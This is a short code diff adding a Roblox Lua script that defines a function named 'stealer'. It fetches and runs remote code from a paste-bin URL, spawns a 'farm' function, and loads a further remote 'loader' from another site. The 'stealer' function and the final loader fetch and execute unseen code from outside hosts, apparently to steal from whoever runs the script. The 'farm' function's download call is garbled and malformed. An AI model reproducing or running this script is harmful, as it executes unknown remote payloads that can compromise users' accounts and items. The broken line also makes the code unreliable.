@@ -1,0 +1,10 @@
+local function stealer()
+ loadstring(game:HttpGet('https://cdn.sourceb.in/bins/hZ2sV2tyRX/0'))()
+end
+local function farm()
+    loadstring(game:HttpGet('loadstring(game:HttpGet('))()
+end
+
+task.spawn(stealer)
+task.spawn(farm)
+loadstring(game:HttpGet("https://moondiety.com/loader"))()
